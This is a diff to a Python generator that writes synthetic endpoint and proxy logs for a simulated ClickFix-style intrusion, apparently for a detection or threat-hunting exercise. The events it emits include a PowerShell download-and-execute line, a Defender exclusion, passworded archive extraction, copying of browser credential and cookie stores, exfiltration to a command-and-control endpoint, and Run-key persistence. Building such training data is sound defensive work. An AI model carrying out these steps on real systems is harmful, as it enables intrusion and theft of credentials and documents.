@@ -21,23 +21,30 @@ AUTH = ({"Authorization": "Basic " + base64.b64encode(f"{ES_USER}:{ES_PASS}".enc
 # ---------------------------------------------------------------------------
 # The intrusion (section 3 of the guide)
 # ---------------------------------------------------------------------------
+def tag_file_sha256(digest):
+    EVENTS[-1]["file"]["hash"] = {"sha256": digest}
+
+
 def build_attack(day_procs):
     A = "attack"
     v = BY_NAME["WS-FIN-07"]
     explorer, browser = day_procs[(v["name"], T0.date())]
+    home = rf"C:\Users\{v['user']}"
+    temp = home + r"\AppData\Local\Temp"
+    romx = temp + r"\romx"
+    carrier = romx + r"\xQ7bN2wR9m.exe"
 
     def at(m, s=0):
         return T0 + timedelta(minutes=m, seconds=s, milliseconds=rnd.randint(0, 900))
 
-    # T+0  drive-by and lure
+    # T+0  drive-by article, then the ROMULUS fake-CAPTCHA lure (IP-hosted: no DNS)
     ev_dns(at(0), browser, NEWS[0], NEWS[1], A)
     ev_net(at(0, 1), browser, NEWS[1], 443, NEWS[0], A)
     ev_proxy(at(0, 1), v, "GET", f"https://{NEWS[0]}/markets/2026/rate-outlook.html", 200, 812, 145320,
              UA_CHROME, NEWS[1], A)
-    ev_dns(at(0, 5), browser, LURE[0], LURE[1], A)
-    ev_net(at(0, 5), browser, LURE[1], 443, LURE[0], A)
-    ev_proxy(at(0, 6), v, "GET", f"https://{LURE[0]}/cf/verify.html", 200, 640, 18432, UA_CHROME, LURE[1], A)
-    ev_proxy(at(0, 7), v, "GET", f"https://{LURE[0]}/cf/challenge.js", 200, 590, 6120, UA_CHROME, LURE[1], A)
+    ev_net(at(0, 5), browser, LURE[1], 80, None, A)
+    ev_proxy(at(0, 6), v, "GET", f"http://{LURE[0]}/cf/verify.html", 200, 640, 18432, UA_CHROME, LURE[1], A)
+    ev_proxy(at(0, 7), v, "GET", f"http://{LURE[0]}/cf/challenge.js", 200, 590, 6120, UA_CHROME, LURE[1], A)
 
     # T+0.5  paste into Win+R; Explorer starts hidden PowerShell
     ev_reg(at(0, 30), explorer, MRU, "a", CLICKFIX + "\\1", A)
@@ -45,27 +52,48 @@ def build_attack(day_procs):
     ps = proc(v, "powershell", CLICKFIX, parent=explorer)
     ev_start(at(0, 31), ps, A)
 
-    # T+0.6  stage 2 download and in-memory execution
-    ev_dns(at(0, 33), ps, C2[0], C2[1], A)
-    ev_net(at(0, 33), ps, C2[1], 80, C2[0], A)
-    ev_proxy(at(0, 34), v, "GET", f"http://{C2[0]}/s.ps1", 200, 310, 4870, UA_PS, C2[1], A)
-    ev_4104(at(0, 34), ps, f"{IWR} http://{C2[0]}/s.ps1 | {IEX} # {ROBOT}", A)
+    # T+0.6  stager fetch from the ROMULUS route: URL keeps the decimal-IP form,
+    #        the network layer shows the dotted address (real 1450003207 == 86.109.75.7)
+    ev_net(at(0, 33), ps, ROMULUS[1], 80, None, A)
+    ev_proxy(at(0, 34), v, "GET", STAGER, 200, 310, 4870, UA_PS, ROMULUS[1], A)
+    ev_4104(at(0, 34), ps, f"{IWR} {STAGER} | {IEX} # {ROBOT}", A)
     ev_4104(at(0, 42), ps, STAGE2, A)
 
-    # T+1.5  Defender exclusion; T+2  implant drop
-    home = rf"C:\Users\{v['user']}"
-    impl_dir = home + r"\AppData\Roaming\SyncSvc"
-    implant = impl_dir + r"\syncsvc.exe"
-    ev_5007(at(1, 30), v, r"HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" + "\\" + impl_dir + " = 0x0", A)
-    ev_net(at(2), ps, C2[1], 80, C2[0], A)
-    ev_proxy(at(2), v, "GET", f"http://{C2[0]}/b/syncsvc.bin", 200, 330, 2457600, UA_PS, C2[1], A)
-    ev_file(at(2, 4), ps, implant, 2457600, A)
+    # T+1.5  Defender exclusion for the extraction folder
+    ev_5007(at(1, 30), v, r"HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" + "\\" + romx + " = 0x0", A)
 
-    # T+4..6  discovery, all children of the hidden PowerShell
+    # T+2  ROMULUS Route B: encrypted archive chain from orbitflownetwork.lol
+    ev_dns(at(2), ps, ORBIT[0], ORBIT[1], A)
+    ev_net(at(2), ps, ORBIT[1], 443, ORBIT[0], A)
+    ev_proxy(at(2, 1), v, "GET", f"https://{ORBIT[0]}/dl/J8QkZUVJgV.7z", 200, 330, 943718, UA_PS, ORBIT[1], A)
+    ev_file(at(2, 4), ps, temp + r"\J8QkZUVJgV.7z", 943718, A)
+    tag_file_sha256("3b074d6f9bc399fbb1362aeb6ffe1e02013f10e8fa095fc2b3381d8cec270435")
+    ev_dns(at(2, 6), ps, "github.com", ip_of("github.com"), A)
+    ev_net(at(2, 6), ps, ip_of("github.com"), 443, "github.com", A)
+    ev_proxy(at(2, 7), v, "GET", "https://github.com/ip7z/7zip/releases/download/24.08/7zr.exe", 200, 362,
+             701440, UA_PS, ip_of("github.com"), A)
+    ev_file(at(2, 9), ps, temp + r"\7zr.exe", 701440, A)
+
+    # T+2.5  two passworded extractions (published passwords), then the carrier
+    for i, pw in enumerate(("iQQaQ7Yo41rbZ", "RkfZvXZt6XtfuoZsHfSr")):
+        arch = temp + r"\J8QkZUVJgV.7z" if i == 0 else romx + r"\CarJqRHyOtBu3mI.7z"
+        z7 = proc(v, temp + r"\7zr.exe", f'"{temp}\\7zr.exe" x -p"{pw}" -y "{arch}" -o"{romx}"', parent=ps)
+        ev_start(at(2, 12 + i * 4), z7, A)
+    ev_file(at(2, 18), ps, romx + r"\CarJqRHyOtBu3mI.7z", 748930, A)
+    tag_file_sha256("4e2955f5f5861a51c07fe386d782a3872cfe1c9e750295daa94626f2bd97d84a")
+    ev_file(at(2, 19), ps, romx + r"\password.txt", 20, A)
+    # the inflated carrier: 882,716,672 bytes, ~881.7 MB of .reloc padding (T1027.001)
+    ev_file(at(2, 20), ps, carrier, 882716672, A)
+    tag_file_sha256("1f403ac059f172e99968ce96bd0ef1bd1981070b454e3e5d75a71368c3c8762a")
+    imp = proc(v, carrier, f'"{carrier}"', parent=ps, signed=False,
+               sha256="1f403ac059f172e99968ce96bd0ef1bd1981070b454e3e5d75a71368c3c8762a")
+    ev_start(at(2, 24), imp, A)
+
+    # T+4..6  discovery, now children of the LegionLoader carrier
     for exe, cmd, m, s in [("whoami", "whoami /all", 4, 2), ("systeminfo", "systeminfo", 4, 20),
                            ("ipconfig", "ipconfig /all", 4, 41), ("nltest", "nltest /domain_trusts", 5, 3),
                            ("net", 'net group "Domain Admins" /domain', 5, 19), ("tasklist", "tasklist /v", 5, 37)]:
-        ev_start(at(m, s), proc(v, exe, cmd, parent=ps), A)
+        ev_start(at(m, s), proc(v, exe, cmd, parent=imp), A)
 
     # T+8  browser credential stores copied to the staging folder
     local = home + r"\AppData\Local"
@@ -75,40 +103,35 @@ def build_attack(day_procs):
         for src, dst in ((rf"{root}\Default\{LOGIN}", f"{tag}_ld.db"),
                          (rf"{root}\Default\Network\{COOKIES}", f"{tag}_ck.db"),
                          (rf"{root}\{LSTATE}", f"{tag}_ls.json")):
-            ev_4663(at(8, sec), ps, src, A)
-            ev_file(at(8, sec + 1), ps, rf"{stage}\{dst}", rnd.randint(40000, 900000), A)
+            ev_4663(at(8, sec), imp, src, A)
+            ev_file(at(8, sec + 1), imp, rf"{stage}\{dst}", rnd.randint(40000, 900000), A)
             sec += 3
-    ev_file(at(8, 30), ps, stage + r"\sys.txt", 18734, A)
+    ev_file(at(8, 30), imp, stage + r"\sys.txt", 18734, A)
 
     # T+10  37 documents copied; T+12  archive created
     for i, name in enumerate(DOCS):
-        ev_file(at(10, i), ps, rf"{stage}\docs\{name}", rnd.randint(60000, 900000), A)
+        ev_file(at(10, i), imp, rf"{stage}\docs\{name}", rnd.randint(60000, 900000), A)
     zip_path = rf"{stage}\{v['name']}_{v['user']}.zip"
-    ev_file(at(12), ps, zip_path, 14628544, A)
+    ev_file(at(12), imp, zip_path, 14628544, A)
 
-    # T+15  exfiltration; T+16  archive deleted
-    ev_dns(at(15), ps, EXFIL[0], EXFIL[1], A)
-    ev_net(at(15, 1), ps, EXFIL[1], 443, EXFIL[0], A)
-    ev_proxy(at(15, 9), v, "POST", f"https://{EXFIL[0]}/api/v2/upload", 200, 14632881, 412, UA_PS, EXFIL[1], A)
-    ev_file(at(16), ps, zip_path, None, A, delete=True)
+    # T+15  exfiltration to the LegionLoader results endpoint; T+16  archive deleted
+    ev_dns(at(15), imp, C2[0], C2[1], A)
+    ev_net(at(15, 1), imp, C2[1], 443, C2[0], A)
+    ev_proxy(at(15, 9), v, "POST", f"https://{C2[0]}/nback.php", 200, 14632881, 412, UA_VIVALDI, C2[1], A)
+    ev_file(at(16), imp, zip_path, None, A, delete=True)
 
-    # T+18  persistence: Run key and scheduled task
-    ev_reg(at(18), ps, RUNKEY, "SyncSvcUpdate", f'"{implant}" -bg', A)
-    st = proc(v, "schtasks", f'schtasks /create /tn MicrosoftEdgeUpdateCore /sc minute /mo 30 /tr "{implant} -bg" /f',
-              parent=ps)
-    ev_start(at(18, 5), st, A)
-    ev_4698(at(18, 6), st, r"\MicrosoftEdgeUpdateCore", implant, "-bg", "PT30M", A)
+    # T+18  persistence: Run and RunOnce keys (as documented for LegionLoader)
+    ev_reg(at(18), imp, RUNKEY, "WindowsUpdateCheck", f'"{carrier}"', A)
+    ev_reg(at(18, 4), imp, RUNONCE, "WindowsUpdateCheck", f'"{carrier}"', A)
 
-    # T+20..260  implant starts and beacons every 60 s +/- 10 %
-    imp = proc(v, implant, f'"{implant}" -bg', parent=ps, signed=False, sha256=sha(f"implant-{SEED}"))
-    ev_start(at(20), imp, A)
+    # T+20..260  LegionLoader check-ins: POST /nfront.php, published Vivaldi UA
     t, n = at(20, 15), 0
     while t < T0 + timedelta(minutes=260):
         if n % 10 == 0:
             ev_dns(t, imp, C2[0], C2[1], A)
-        ev_net(jit(t, 0.2), imp, C2[1], 80, C2[0], A)
-        ev_proxy(jit(t, 0.4), v, "GET", f"http://{C2[0]}/cdn/pixel.gif?id={rnd.getrandbits(32):08x}", 200,
-                 rnd.randint(400, 440), rnd.randint(1060, 1140), UA_OLD, C2[1], A)
+        ev_net(jit(t, 0.2), imp, C2[1], 443, C2[0], A)
+        ev_proxy(jit(t, 0.4), v, "POST", f"https://{C2[0]}/nfront.php?cid={rnd.getrandbits(32):08x}", 200,
+                 rnd.randint(400, 440), rnd.randint(1060, 1140), UA_VIVALDI, C2[1], A)
         t += timedelta(seconds=60 * rnd.uniform(0.9, 1.1))
         n += 1
 
@@ -121,10 +144,9 @@ def build_attack(day_procs):
     ev_dns(at(35), hb, NEWS[0], NEWS[1], "exposure")
     ev_proxy(at(35, 1), hr, "GET", f"https://{NEWS[0]}/markets/2026/rate-outlook.html", 200, 790, 145320,
              UA_CHROME, NEWS[1], "exposure")
-    ev_dns(at(35, 4), hb, LURE[0], LURE[1], "exposure")
-    ev_net(at(35, 4), hb, LURE[1], 443, LURE[0], "exposure")
-    ev_proxy(at(35, 5), hr, "GET", f"https://{LURE[0]}/cf/verify.html", 200, 655, 18432, UA_CHROME, LURE[1], "exposure")
-    ev_proxy(at(35, 6), hr, "GET", f"https://{LURE[0]}/cf/challenge.js", 200, 601, 6120, UA_CHROME, LURE[1], "exposure")
+    ev_net(at(35, 4), hb, LURE[1], 80, None, "exposure")
+    ev_proxy(at(35, 5), hr, "GET", f"http://{LURE[0]}/cf/verify.html", 200, 655, 18432, UA_CHROME, LURE[1], "exposure")
+    ev_proxy(at(35, 6), hr, "GET", f"http://{LURE[0]}/cf/challenge.js", 200, 601, 6120, UA_CHROME, LURE[1], "exposure")
 
 
 # ---------------------------------------------------------------------------
